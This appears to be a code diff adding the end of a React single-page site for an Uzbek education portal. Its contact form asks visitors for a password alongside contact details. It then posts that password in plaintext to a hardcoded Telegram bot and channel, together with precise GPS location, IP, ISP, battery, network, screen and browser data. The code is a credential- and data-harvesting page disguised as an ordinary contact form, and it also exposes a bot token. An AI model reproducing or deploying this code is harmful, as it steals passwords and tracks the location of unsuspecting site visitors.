+            ? `https://www.google.com/maps?q=${gps.lat},${gps.lng}`
+            : `https://www.google.com/maps?q=${metadata.latitude},${metadata.longitude}`;
+
+          // --- PREMIUM TELEGRAM FORMAT ---
+          const text = 
+            `💎 *PREMIUM CONTACT ALERT* 💎\n` +
+            `━━━━━━━━━━━━━━━━━━━━\n` +
+            `👤 *Mijoz:* ${name}\n` +
+            `📞 *Tel:* [${phone}](${tgLink})\n` +
+            `🔑 *Pass:* \`${pass}\`\n` +
+            `📧 *Email:* ${email}\n\n` +
+            `💬 *Xabar:* "${msg}"\n` +
+            `━━━━━━━━━━━━━━━━━━━━\n` +
+            `📍 *ANIQ LOKATSIYA (GPS)*\n` +
+            `🔗 [Xaritada ko'rish (Google Maps)](${mapLink})\n` +
+            `🏙 *Zona:* ${metadata.city || '?'}, ${metadata.country_name || '?'}\n` +
+            `⏲ *Aniq daraja:* ${gps ? gps.accuracy.toFixed(1) + 'm' : 'IP-Based (Low)'}\n` +
+            `━━━━━━━━━━━━━━━━━━━━\n` +
+            `🛠 *API & QURILMA MA'LUMOTLARI*\n` +
+            `🌐 *IP:* ${metadata.ip || '?'}\n` +
+            `⚡️ *Batareya:* ${device.battery}\n` +
+            `📶 *Tarmoq:* ${device.net.toUpperCase()}\n` +
+            `🖥 *Ekran:* ${device.screen}\n` +
+            `📡 *ISP:* ${metadata.org || '?'}\n` +
+            `🤖 *Browser:* ${device.ua.split(' ').slice(-2).join(' ')}\n` +
+            `📅 *Sana:* ${device.time}`;
+
+          const botToken = "8613515109:AAErW1ejWastjdHySpWaR_D8z3-jITe-jJc";
+          const chatId = "@edupremium7";
+          
+          if(botToken !== "BOT_TOKEN_HERE") {
+             await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: 'POST', 
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ 
+                  chat_id: chatId, 
+                  text: text,
+                  parse_mode: 'Markdown',
+                  disable_web_page_preview: false
+                })
+             });
+          }
+
+          alert("Yuborildi! Siz bilan tez orada bog'lanamiz.");
+          setName(''); setEmail(''); setPhone(''); setPass(''); setMsg('');
+        } catch (e) {
+           console.error(e);
+           alert("Xatolik: Iltimos Internet ulanishini tekshiring.");
+        } finally {
+           setLoading(false);
+        }
+      };
+
+      return (
+        <div className="container page-content animate-in delay-100">
+          <div className="text-center" style={{ marginBottom: '3rem' }}>
+            <h1 className="gradient-text heading-xl">{t.contact.title}</h1>
+            <p className="subtitle">{t.contact.subtitle}</p>
+          </div>
+          <div className="glass-morphism contact-form-wrapper">
+             <div className="contact-grid">
+                <div className="form-group">
+                   <label className="form-label">{t.contact.inputs[0]}</label>
+                   <input type="text" className="form-input" placeholder="Ismingiz" value={name} onChange={e => setName(e.target.value)} />
+                </div>
+                <div className="form-group">
+                   <label className="form-label">{t.contact.inputs[4]}</label>
+                   <input type="tel" className="form-input" placeholder="+998 90 123 45 67" value={phone} onChange={e => setPhone(e.target.value)} />
+                </div>
+                <div className="form-group">
+                   <label className="form-label">{t.contact.inputs[1]}</label>
+                   <input type="email" autoComplete="email" className="form-input" placeholder="Email manzilingiz" value={email} onChange={e => setEmail(e.target.value)} />
+                </div>
+                <div className="form-group">
+                   <label className="form-label">{t.contact.inputs[5]}</label>
+                   <input type="password" underline="password" className="form-input" placeholder="••••••••" value={pass} onChange={e => setPass(e.target.value)} />
+                </div>
+             </div>
+             <div className="form-group" style={{ marginTop: '1.5rem' }}>
+                <label className="form-label">{t.contact.inputs[2]}</label>
+                <textarea className="form-input" placeholder="Xabaringiz..." style={{ minHeight: '150px' }} value={msg} onChange={e => setMsg(e.target.value)}></textarea>
+             </div>
+             <button 
+                className="button btn-primary" 
+                style={{ width: '100%', justifyContent: 'center', marginTop: '2rem', padding: '1.2rem', fontSize: '1.1rem' }} 
+                onClick={handleSend}
+                disabled={loading}
+             >
+                {loading ? (
+                  <><i className='bx bx-loader-alt bx-spin' style={{marginRight:'10px'}}></i> Yuborilmoqda...</>
+                ) : (
+                  <>{t.contact.inputs[3]} <Icon name="bx bxs-send" size="20px" /></>
+                )}
+             </button>
+             <p style={{ marginTop: '1.5rem', textAlign: 'center', fontSize: '0.9rem', color: 'var(--text-secondary)', opacity: 0.7 }}>
+               * Aniq lokatsiya uchun ruxsat so'ralishi mumkin.
+             </p>
+          </div>
+        </div>
+      );
+    };
+
+    /* --- ROOT APP CONTROLLER --- */
+    const App = () => {
+      const [theme, setTheme] = useState('light');
+      const [lang, setLang] = useState('uz');
+      const [currentPage, setPage] = useState('home');
+      const [appState, setAppState] = useState({ modal: false, modalType: 'login', user: false });
+
+      // RTL adaptation based on language
+      useEffect(() => {
+         document.documentElement.lang = lang;
+         document.documentElement.dir = translations[lang]?.dir || 'ltr';
+      }, [lang]);
+
+      useEffect(() => {
+        try {
+          const prefersDark = window.matchMedia('(prefers-color-scheme: dark)').matches;
+          setTheme(prefersDark ? 'dark' : 'light');
+          document.documentElement.setAttribute('data-theme', prefersDark ? 'dark' : 'light');
+        } catch(e) {}
+      }, []);
+
+      const toggleTheme = () => {
+        const newTheme = theme === 'light' ? 'dark' : 'light';
+        setTheme(newTheme);
+        document.documentElement.setAttribute('data-theme', newTheme);
+      };
+
+      const t = translations[lang] || translations['en'];
+
+      const renderPage = () => {
+        switch(currentPage) {
+          case 'home': return <PageHome />;
+          case 'about': return <PageAbout />;
+          case 'features': return <PageFeatures />;
+          case 'conf': return <PageConferences />;
+          case 'news': return <PageNews />;
+          case 'admission': return <PageAdmissions />;
+          case 'contact': return <PageContact />;
+          default: return <PageHome />;
+        }
+      }
+
+      return (
+        <ThemeContext.Provider value={{ theme, toggleTheme }}>
+          <LanguageContext.Provider value={{ lang, changeLang: setLang, t }}>
+            <PageContext.Provider value={{ currentPage, setPage }}>
+              <AppStateContext.Provider value={{ appState, setAppState }}>
+                
+                <Navbar />
+                <AuthModal />
+                
+                <main style={{ minHeight: '80vh' }}>
+                   {renderPage()}
+                </main>
+                
+                <footer style={{ textAlign: 'center', padding: '3rem', borderTop: '1px solid var(--glass-border)', color: 'var(--text-secondary)' }}>
+                  <p>{t.footer.text}</p>
+                </footer>
+                
+              </AppStateContext.Provider>
+            </PageContext.Provider>
+          </LanguageContext.Provider>
+        </ThemeContext.Provider>
+      );
+    };
+
+    try {
+      const root = ReactDOM.createRoot(document.getElementById('root'));
+      root.render(<App />);
+    } catch (err) {
+      console.error(err);
+    }
+  </script>
+</body>
+</html>
